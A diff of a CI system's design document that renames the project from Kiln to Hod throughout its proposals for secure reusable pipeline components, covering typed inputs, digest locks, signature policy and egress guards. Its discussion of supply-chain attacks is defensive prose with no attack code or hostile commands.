   - Results are files at `$(step.results.<name>.path)`. Only `string` is stable; `array` and `object` sit behind feature flags.
 - **Bundles** are Tasks and Pipelines in an OCI image, fetched by the bundles resolver ([docs](https://tekton.dev/docs/pipelines/bundle-resolver/)).
   - A bundle can be pinned `@sha256:`, and the resolved `refSource` records the digest.
@@ -289,7 +289,7 @@ Before planning C3, more research on egress filtering: published bypasses of har
   - a step that adds `commands` or `environment` stops being a plugin and loses both.
 - Authors are told to treat settings and the workspace as untrusted: no settings that run scripts, and no settings read from workspace files.
 - The workspace is shared (`/woodpecker`).
-- **Lesson:** because a plugin step runs only the image's own code, giving it a secret means something. Kiln's job container can't offer that.
+- **Lesson:** because a plugin step runs only the image's own code, giving it a secret means something. Hod's job container can't offer that.
 
 ### Concourse resource types
 
@@ -317,7 +317,7 @@ Before planning C3, more research on egress filtering: published bypasses of har
 - Orbs are packaged config (commands, jobs, executors) in CircleCI's registry, labelled certified (by CircleCI), partner or community.
 - Using anything but certified orbs is an org-admin opt-in ([docs](https://circleci.com/docs/orbs/use/orb-intro)).
 - CircleCI's January 2023 breach was of the platform (stolen session tokens), not of orbs ([report](https://circleci.com/blog/jan-4-2023-incident-report)). ADR-0006's "security incident vector" wording should say that more carefully.
-- **Lesson:** a vendor-run registry with tiers works, but it's a hosted service. Kiln said no marketplace (VISION.md).
+- **Lesson:** a vendor-run registry with tiers works, but it's a hosted service. Hod said no marketplace (VISION.md).
 
 ### Dagger modules
 
@@ -395,19 +395,19 @@ harden-runner watches a job's outgoing connections and can block all but an allo
 4. **Egress is the last line.** Every payload sent data out. A component's `network:` that is actually enforced would have stopped several of these. The secrets plan left that for "milestone 4 or later, needs microVMs or a proxy". Guard components (proposal 10) are a way to do it on ordinary container runners.
 5. **Half of the 2026 incidents weren't about actions at all** (stolen accounts pushing workflows). Components can't fix those. Release rules on secrets (S4) can.
 
-## What other systems got wrong, and the rule Kiln should take
+## What other systems got wrong, and the rule Hod should take
 
-| Mistake | Where | Rule for Kiln |
+| Mistake | Where | Rule for Hod |
 |---|---|---|
 | Untyped string inputs | GitHub actions, Buildkite env vars, Woodpecker `PLUGIN_*` | Typed inputs and outputs, checked when the pipeline compiles, in the same CEL type system as job outputs |
 | Inputs spliced into script text | GitHub `${{ inputs.x }}` in `run:`; GitLab `$[[ ]]` textual YAML interpolation | Inputs reach code as env vars and files, never as text in a script (env vars already prevent injection; secrets stay files only). Templates expand structurally (typed IR nodes), not as text |
 | Mutable tags, pins added later, no transitive lock | GitHub until Oct 2026; GitLab Functions (tags only); Buildkite (git tags) | A digest lock of the whole closure from day one, including the images components run, enforced on the runner |
 | Code tied to a runner-shipped interpreter | GitHub Node 16/20/24; Azure `Node*` handlers | Components bring their own runtime (image, static binary or WASM); the runner ships none |
 | The call site can override the component's code | GitHub composite steps; GitLab `run:` mixing | A `uses:` step can't add `run:` or swap `image:`. `env:` and `dir:` stay allowed (proxies, CA certificates, debugging), except on steps whose secrets are released because of the component's identity (Tekton's full seal, only where it buys something) |
-| Components call the forge API with the job's token | Most GitHub actions (`github-script`, release actions) | Forge calls through Kiln's API; anything it doesn't wrap is an explicit grant (`forge: [issues:write]`), a short-lived token with only those permissions for that step, like GitHub's `permissions:` |
+| Components call the forge API with the job's token | Most GitHub actions (`github-script`, release actions) | Forge calls through Hod's API; anything it doesn't wrap is an explicit grant (`forge: [issues:write]`), a short-lived token with only those permissions for that step, like GitHub's `permissions:` |
 | Secrets can't be declared, so they're passed as strings | GitHub composite actions | `needs.secrets` in the manifest, granted per step, delivered as files |
-| No testing story for authors | GitHub (people use `act`) | `kiln component test` runs the manifest's examples locally, like Buildkite's plugin-tester |
-| A hosted registry as the trust anchor | CircleCI orbs, the GitHub Marketplace | Any OCI registry, trust by signature and org policy; optional mirroring through the Kiln server |
+| No testing story for authors | GitHub (people use `act`) | `hod component test` runs the manifest's examples locally, like Buildkite's plugin-tester |
+| A hosted registry as the trust anchor | CircleCI orbs, the GitHub Marketplace | Any OCI registry, trust by signature and org policy; optional mirroring through the Hod server |
 | Experimental for years, runner binary missing | GitLab Functions | Ship it whole: the runner already has everything; no extra binary in the job's image |
 
 ## Proposals
@@ -454,40 +454,40 @@ cache: { by: [inputs, os, arch] }
   - it fits components that are logic plus HTTP (setup downloads, auth file writers, API calls), not ones that wrap a CLI;
   - it needs a prototype before it's promised (choice 10).
 
-### 2. A typed contract, shared with the rest of Kiln
+### 2. A typed contract, shared with the rest of Hod
 
 - **Inputs** use the output types (`string`, `bool`, `int`, `list(string)`, plus maps when matrices need them). They're checked against `with:` when the pipeline compiles, including CEL expressions: `with: { message: '${{ jobs.plan.outputs.version }}' }` is type-checked like `env:` is today.
-- **Inputs are delivered as env vars and as files**, one per value in `$KILN_INPUTS/<name>` like outputs, plus `$KILN_INPUTS.json` for components that want one document (Concourse's stdin). Env vars keep authoring as easy as GitHub's `INPUT_X`, and they already prevent injection: the hole is pasting values into script text, which never happens. Secrets stay files only.
-- **Outputs** use the existing `$KILN_OUTPUTS` contract unchanged. Later steps read them as `steps.<id>.outputs`, which is KIL-73 and should be built with components.
-- **Exports are declared** (`exports: { path: true, env: [GOROOT] }`) and written to `$KILN_EXPORTS` as JSON lines (GitLab's format).
+- **Inputs are delivered as env vars and as files**, one per value in `$HOD_INPUTS/<name>` like outputs, plus `$HOD_INPUTS.json` for components that want one document (Concourse's stdin). Env vars keep authoring as easy as GitHub's `INPUT_X`, and they already prevent injection: the hole is pasting values into script text, which never happens. Secrets stay files only.
+- **Outputs** use the existing `$HOD_OUTPUTS` contract unchanged. Later steps read them as `steps.<id>.outputs`, which is KIL-73 and should be built with components.
+- **Exports are declared** (`exports: { path: true, env: [GOROOT] }`) and written to `$HOD_EXPORTS` as JSON lines (GitLab's format).
   - Because the compiler knows which names a component may set, it reports two components setting `GOROOT`, or a step's own `env:` overriding an export, before anything runs.
   - The step cache knows what to restore on a hit. An undeclared export is refused when the step ends, as a bad output is.
-  - Exports can't set `KILN_*`, `PATH` directly (only through `path: true`), or names on the existing reserved list.
-- **The `uses:` step is sealed only where it matters.** It can't add `run:` or swap `image:`. `env:` and `dir:` are allowed, because callers need proxies, CA certificates and debug flags, and the pipeline's author is trusted anyway. The full seal (Tekton's: no `env:` at all) applies only to steps whose secrets are released because of which component they run, such as "only signed `kiln/deploy` gets `PROD_KEY`". There, an added `LD_PRELOAD` would turn a trusted component into arbitrary code holding the secret (choice 6).
+  - Exports can't set `HOD_*`, `PATH` directly (only through `path: true`), or names on the existing reserved list.
+- **The `uses:` step is sealed only where it matters.** It can't add `run:` or swap `image:`. `env:` and `dir:` are allowed, because callers need proxies, CA certificates and debug flags, and the pipeline's author is trusted anyway. The full seal (Tekton's: no `env:` at all) applies only to steps whose secrets are released because of which component they run, such as "only signed `hod/deploy` gets `PROD_KEY`". There, an added `LD_PRELOAD` would turn a trusted component into arbitrary code holding the secret (choice 6).
 
 ### 3. One lock for the whole closure, verified on the runner
 
-- `kiln.lock` records, for every component reached, transitive ones included:
-  - the reference as written (`kiln/setup-go@v1`);
+- `hod.lock` records, for every component reached, transitive ones included:
+  - the reference as written (`hod/setup-go@v1`);
   - the version it resolved to (`1.4.2`) and the digest;
   - the registry repository;
   - the signer identity that was verified.
 
   It also records the digests of the images those components run.
 - **The server resolves.** The compiler reads the lock and refuses a component that isn't in it. The runner pulls by digest only, so a registry tag that moves changes nothing until someone updates the lock.
-- **`kiln components update`** re-resolves, shows the diff of manifests (new secrets, new network hosts, a switch to `runs: job` are called out), and writes the lock. `--verify` checks the lock is current, for a required check (GitHub's `--verify`).
-- **A tag-move alarm:** when updating, Kiln compares each already-locked version's tag with the digest it had. `1.4.2` pointing to a new digest is reported as a probable compromise, not taken as an update. That's the trivy-action signal (75 of 76 tags rewritten).
+- **`hod components update`** re-resolves, shows the diff of manifests (new secrets, new network hosts, a switch to `runs: job` are called out), and writes the lock. `--verify` checks the lock is current, for a required check (GitHub's `--verify`).
+- **A tag-move alarm:** when updating, Hod compares each already-locked version's tag with the digest it had. `1.4.2` pointing to a new digest is reported as a probable compromise, not taken as an update. That's the trivy-action signal (75 of 76 tags rewritten).
 - **A cooldown:** org policy sets a minimum age before a new version is taken. Renovate's `minimumReleaseAge` is the prior art. It defaults to 0 for an org's own and first-party components, and to some days for third-party ones (choice 7).
 - **Updates from bots:** document the lock format and add a Renovate manager upstream, so Renovate and Dependabot-style PRs work. GitHub had Dependabot regenerate lock entries from day one of GA.
 
 ### 4. Trust: signatures and org policy, checked on the server
 
 - **Verify Sigstore bundles** stored as OCI referrers.
-  - Policy names allowed **signer identities**, not just registries: for example "built by `github.com/kiln-ci/kiln-components/.github/workflows/release.yml` on a `refs/tags/*` ref", the way `cosign verify --certificate-identity` does.
+  - Policy names allowed **signer identities**, not just registries: for example "built by `github.com/hod-ci/hod-components/.github/workflows/release.yml` on a `refs/tags/*` ref", the way `cosign verify --certificate-identity` does.
   - Source patterns are anchored globs, never regexes (Tekton's CVE).
-- **Self-hosted reality:** public Fulcio only issues certificates for identities from OIDC issuers it trusts, such as GitHub and GitLab, not a self-hosted Kiln. That's the same wall PyPI's trusted publishing puts up (ci-migration README). So:
+- **Self-hosted reality:** public Fulcio only issues certificates for identities from OIDC issuers it trusts, such as GitHub and GitLab, not a self-hosted Hod. That's the same wall PyPI's trusted publishing puts up (ci-migration README). So:
   - components built on GitHub or GitLab can be signed keylessly;
-  - components built on Kiln are signed with a key the org holds, or by a private Fulcio;
+  - components built on Hod are signed with a key the org holds, or by a private Fulcio;
   - the policy accepts both kinds of identity.
 - **Org policy** in the org config repo:
   - allowed sources and signers;
@@ -508,7 +508,7 @@ cache: { by: [inputs, os, arch] }
 
 ### 6. Templates expand structurally, and can be required
 
-- A template's typed inputs are substituted into IR nodes, not into text, so an input can't add YAML keys or jobs. Expansion happens when the pipeline compiles, and `kiln plan --expand` shows the result with an origin on every job (`origin: acme/templates/go-service@3.1.0`), as cache presets already have.
+- A template's typed inputs are substituted into IR nodes, not into text, so an input can't add YAML keys or jobs. Expansion happens when the pipeline compiles, and `hod plan --expand` shows the result with an origin on every job (`origin: acme/templates/go-service@3.1.0`), as cache presets already have.
 - Templates can use step components. They're locked in the same closure.
 - **Later, required templates** (Azure). An org policy says, for example, "a job that is granted `PROD_DEPLOY` or deploys to `environment: production` must come from `acme/templates/deploy@^3`". The origin recorded on each compiled job makes this a check when the pipeline compiles. GitHub and GitLab can't do this.
 
@@ -516,7 +516,7 @@ cache: { by: [inputs, os, arch] }
 
 - `post:` runs at the end of the job, even on failure or cancellation, in reverse order (GitHub's `post` and Buildkite's `pre-exit`).
 - It runs in the component's own run mode, with the same grants.
-- `kiln-components/oci-login` uses it to delete the Docker config it wrote.
+- `hod-components/oci-login` uses it to delete the Docker config it wrote.
 
 ### 8. Costs, and how developers get past the rules
 
@@ -526,22 +526,22 @@ GitHub's loose rules exist for good reasons: they make things quick and flexible
 |---|---|---|---|
 | Typed inputs | Every value fits, nothing to declare | A few lines for quick hacks | An untyped input is a string; types are opt-in |
 | Inputs never pasted into scripts | n/a | Nothing (env vars as well as files) | Not needed |
-| No runtime shipped by Kiln | JavaScript actions start instantly and run on every OS from one codebase | Image pulls cost seconds; one codebase for every OS, until WASM | Shell-script components run in the job with no image; `requires: node` uses the job image's Node; runners cache images |
-| Seal on identity-released steps | Callers tweak env freely | Little; only on steps that get a secret because of the component | `kiln component vendor` |
+| No runtime shipped by Hod | JavaScript actions start instantly and run on every OS from one codebase | Image pulls cost seconds; one codebase for every OS, until WASM | Shell-script components run in the job with no image; `requires: node` uses the job image's Node; runners cache images |
+| Seal on identity-released steps | Callers tweak env freely | Little; only on steps that get a secret because of the component | `hod component vendor` |
 | No ambient forge token | `GITHUB_TOKEN` makes any API call zero-setup | Zero setup | `forge: [issues:write]` on the step |
-| Lock, tag-move alarm, cooldown | New versions apply at once | Urgent fixes wait; an innocent re-tag stops updates | `kiln components update <name> --now` (records why); one command accepts a moved tag; own and first-party components never wait |
+| Lock, tag-move alarm, cooldown | New versions apply at once | Urgent fixes wait; an innocent re-tag stops updates | `hod components update <name> --now` (records why); one command accepts a moved tag; own and first-party components never wait |
 
 **Three ways out that always work:**
 1. A plain `run:` step. Components are a convenience, never the only way to do something.
-2. `kiln component vendor <name>` copies a component into the repo as a local component you can edit. If a component doesn't fit, you fork it in one command instead of waiting on its author.
+2. `hod component vendor <name>` copies a component into the repo as a local component you can edit. If a component doesn't fit, you fork it in one command instead of waiting on its author.
 3. Strictness grows with what's at stake: tight near secrets and production, out of the way everywhere else.
 
 ### 9. Authoring
 
-- **`kiln component init`** makes a skeleton with `component.yaml` and a Dockerfile, or a Rust static-binary template.
-- **`kiln component test`** runs `examples:` from the manifest through the real engine, locally, and checks outputs and exports (Buildkite's plugin-tester).
-- **`kiln component publish`** pushes the artifact, attaches the signature and generates docs from the manifest. The docs are a page in the Kiln UI, not a marketplace.
-- **Local components:** `uses: ./.kiln/components/setup-toolchain` works without publishing. uv has three local composite actions, and its local `setup-uv-toolchain` is used 61 times (ci-migration/uv.md). It's locked by content hash.
+- **`hod component init`** makes a skeleton with `component.yaml` and a Dockerfile, or a Rust static-binary template.
+- **`hod component test`** runs `examples:` from the manifest through the real engine, locally, and checks outputs and exports (Buildkite's plugin-tester).
+- **`hod component publish`** pushes the artifact, attaches the signature and generates docs from the manifest. The docs are a page in the Hod UI, not a marketplace.
+- **Local components:** `uses: ./.hod/components/setup-toolchain` works without publishing. uv has three local composite actions, and its local `setup-uv-toolchain` is used 61 times (ci-migration/uv.md). It's locked by content hash.
 
 ### 10. Guard components: harden-runner, declared in the pipeline
 
@@ -551,7 +551,7 @@ A guard watches and limits a whole job, like harden-runner. It's declared in the
 jobs:
   build:
     guards:
-      - uses: kiln/egress-guard@v1
+      - uses: hod/egress-guard@v1
         with:
           mode: block                       # or audit: record every connection
           allow: [registry.npmjs.org, proxy.golang.org]
@@ -560,7 +560,7 @@ jobs:
 ```
 
 ```yaml
-# component.yaml of kiln/egress-guard
+# component.yaml of hod/egress-guard
 runs: container
 lifetime: job                 # starts before the first step, stops after the last
 needs:
@@ -568,9 +568,9 @@ needs:
   dns: true                   # the runner points the job's DNS at this container
 ```
 
-**How each of harden-runner's tricks maps to Kiln:**
+**How each of harden-runner's tricks maps to Hod:**
 
-| harden-runner | Kiln | Works on shared container runners? |
+| harden-runner | Hod | Works on shared container runners? |
 |---|---|---|
 | Downloads its agent at run time, checks a hard-coded checksum | The agent is in the component's image, locked by digest | Yes, and nothing is downloaded during the job |
 | systemd service, so it outlives its step | `lifetime: job`: run like a service container, from before the first step to after the last (reusing ADR-0016's code) | Yes |
@@ -584,22 +584,22 @@ needs:
 - **A job with a guard always gets a network namespace of its own**, never the host's, as a job with services already does (ADR-0016). Otherwise `NET_ADMIN` would reach the machine.
 - **Later steps can't switch a guard off.** They don't have `NET_ADMIN`, and the guard is in another container.
 - **Guards fail closed.** If the runner can't give a guard what it asks for (a host executor, a pool without VMs for `root: true`), the job fails before its first step and says why. Never harden-runner's silent no-op. The run's page lists the guards that were active.
-- **The pipeline declares guards, and the org config repo sets the minimum.** Someone who can edit a pipeline can delete its guard, and so can an attacker with a stolen token (GhostAction, wfx-loot). The org config repo can require one, for example "every job granted a production secret runs `kiln/egress-guard` in block mode", and the compiler refuses pipelines that don't comply.
+- **The pipeline declares guards, and the org config repo sets the minimum.** Someone who can edit a pipeline can delete its guard, and so can an attacker with a stolen token (GhostAction, wfx-loot). The org config repo can require one, for example "every job granted a production secret runs `hod/egress-guard` in block mode", and the compiler refuses pipelines that don't comply.
 - **`NET_ADMIN`, `dns` and `root` are capabilities only the org can allow.** By default only first-party guards may ask for them.
 
-**What it gives Kiln:**
+**What it gives Hod:**
 - **A component's `network:` gets enforced.** When a job has an egress guard, the runner hands it the union of the job's and its components' `network:` lists.
 - **Audit mode writes the allowlist for you**: run once in audit, and copy the hosts each step contacted from the run's page.
-- **Vendors can ship guards.** A StepSecurity-style agent becomes a Kiln guard component with no host install.
+- **Vendors can ship guards.** A StepSecurity-style agent becomes a Hod guard component with no host install.
 
 **Limits:**
 - A DNS proxy plus firewall sees which hosts a job talks to, not what it sends over TLS. That's harden-runner's limit too, and enough to enforce an allowlist.
 - Code that connects to a raw IP address without a DNS lookup is blocked in block mode, and in audit mode it shows up as an IP address.
 - The host executor and macOS jobs have no network namespace to give, so guards fail there until VM pools exist.
 
-## Where Kiln could lead
+## Where Hod could lead
 
-| | GitHub Actions | GitLab (components + Functions) | Tekton | Dagger | Kiln, if built as above |
+| | GitHub Actions | GitLab (components + Functions) | Tekton | Dagger | Hod, if built as above |
 |---|---|---|---|---|---|
 | Typed inputs and outputs, checked when the pipeline compiles | no (strings) | yes, at runtime | params typed; most results string | yes (code) | yes, in the same CEL types as job outputs |
 | Lock of the whole closure | since Oct 2026, actions only | no (tags) | digest per bundle | per module | from day one, images included |
@@ -609,8 +609,8 @@ needs:
 | Network allowlist actually enforced | through harden-runner, a third-party paid product | no | no | no | an egress guard component on any Linux container runner; `runs: wasm` later |
 | Guards declared in the pipeline, without root on the machine | no (root on a throwaway VM) | no | no | no | yes, `lifetime: job` with `NET_ADMIN` in the job's own network |
 | Safe caching of pure components | no | no | no | yes, by default | yes, opt-in |
-| Same behaviour on a laptop | `act`, approximate | no | no | yes | yes (`kiln run` shares the engine) |
-| Forge-neutral | no | GitLab only | yes | yes | yes, forge calls through Kiln's API |
+| Same behaviour on a laptop | `act`, approximate | no | no | yes | yes (`hod run` shares the engine) |
+| Forge-neutral | no | GitLab only | yes | yes | yes, forge calls through Hod's API |
 | "Must use this template" policy | no | partly (compliance pipelines) | no | no | yes, from job origins |
 
 The features nobody has are **tag-move alarms with cooldowns**, and an **enforced network allowlist declared in the pipeline** through guard components, with no root and no agent installed on machines. Both answer the 2026 incidents directly. The rest is doing what others have shown works, but all of it together and from the first release.
@@ -621,12 +621,12 @@ Superseded by the phases in [design/components.md](../components.md): C1 there h
 
 1. `runs: container` and `runs: job`. No `wasm`, no nesting of step components.
 2. Typed inputs, outputs, declared exports, `post:`, `needs.secrets`, `requires:`.
-3. Local-path components, and OCI components resolved into `kiln.lock` by digest, closure included. Signature verification with a key; keyless Sigstore and policy files come next.
+3. Local-path components, and OCI components resolved into `hod.lock` by digest, closure included. Signature verification with a key; keyless Sigstore and policy files come next.
 4. `steps.<id>.outputs` (KIL-73).
-5. Four first-party components: `setup-go` (`runs: job`), `npm-auth` (`runs: job`), `oci-login` (`runs: job` with `post:`) and `slack-notify` or `forge-comment` (`runs: container`, secrets, through Kiln's API).
-6. `kiln component test`.
+5. Four first-party components: `setup-go` (`runs: job`), `npm-auth` (`runs: job`), `oci-login` (`runs: job` with `post:`) and `slack-notify` or `forge-comment` (`runs: container`, secrets, through Hod's API).
+6. `hod component test`.
 
-Then `kiln/egress-guard` (proposal 10), because it delivers the network enforcement the incidents call for; templates; trust policy and mirroring; and third-party components (KIL-96).
+Then `hod/egress-guard` (proposal 10), because it delivers the network enforcement the incidents call for; templates; trust policy and mirroring; and third-party components (KIL-96).
 
 ## Open choices
 
@@ -641,7 +641,7 @@ Then `kiln/egress-guard` (proposal 10), because it delivers the network enforcem
    - *Recommendation:* OCI and local paths, no git. Git refs are the mutable thing that keeps getting attacked, and GitLab is dropping them.
 4. **How inputs reach the code.**
    - *Others:* Woodpecker and Buildkite use env vars. Concourse uses JSON on stdin. GitLab uses expressions in `exec` args. Tekton uses env.
-   - *Recommendation:* env vars and one file per input in `$KILN_INPUTS`, plus a JSON document. Secrets stay files only. Nothing is ever pasted into script text.
+   - *Recommendation:* env vars and one file per input in `$HOD_INPUTS`, plus a JSON document. Secrets stay files only. Nothing is ever pasted into script text.
 5. **Exports.**
    - *Others:* GitHub uses undeclared `GITHUB_ENV` and `GITHUB_PATH`. GitLab uses an undeclared `export_file`.
    - *Recommendation:* declared in the manifest and checked when the pipeline compiles, as above.
@@ -650,10 +650,10 @@ Then `kiln/egress-guard` (proposal 10), because it delivers the network enforcem
    - *Recommendation:* allow it, for proxies, CA certificates and debugging. Refuse it only on steps whose secrets are released because of which component they run, so `LD_PRELOAD` can't hijack a trusted component.
 7. **Cooldown default for third-party versions.**
    - *Others:* GitHub and GitLab have none. Renovate's `minimumReleaseAge` is opt-in, and its users commonly set 3–14 days.
-   - *Recommendation:* 7 days for third-party components, 0 for first-party and the org's own, overridable per entry. `kiln components update <name> --now` skips the wait for an urgent fix and records why.
-8. **Signing for components built on Kiln.**
+   - *Recommendation:* 7 days for third-party components, 0 for first-party and the org's own, overridable per entry. `hod components update <name> --now` skips the wait for an urgent fix and records why.
+8. **Signing for components built on Hod.**
    - *Others:* Tekton Chains signs with keys or keyless. Public Fulcio trusts GitHub and GitLab issuers only.
-   - *Recommendation:* accept keyless signatures from known issuers and org keys. Revisit a Kiln-run Fulcio after OIDC (S6).
+   - *Recommendation:* accept keyless signatures from known issuers and org keys. Revisit a Hod-run Fulcio after OIDC (S6).
 9. **Nesting step components.**
    - *Others:* GitHub allows 10 levels of composites. GitLab Functions allow `run:` lists with no stated limit.
    - *Recommendation:* not in C1. Templates cover composition. If nesting is added later, limit it to 3 levels and lock the closure.
@@ -669,7 +669,7 @@ Then `kiln/egress-guard` (proposal 10), because it delivers the network enforcem
 
 13. **Guard components.**
     - *Others:* GitHub has harden-runner, an action that takes root on the VM. Its self-hosted version is an agent installed on the machine. No CI system lets a pipeline declare a guard without root.
-    - *Recommendation:* `guards:` on jobs, with `lifetime: job`, `NET_ADMIN` in the job's own network and `dns: true`, after C1. The first one is first-party `kiln/egress-guard`.
+    - *Recommendation:* `guards:` on jobs, with `lifetime: job`, `NET_ADMIN` in the job's own network and `dns: true`, after C1. The first one is first-party `hod/egress-guard`.
 14. **Root for components on VM-per-job pools.**
     - *Others:* GitHub gives every step root on a throwaway VM.
     - *Recommendation:* `needs: { root: true }`, allowed only on pools that give each job its own VM and only for components the org lists. It's refused on shared container runners. It waits for the microVM executor.
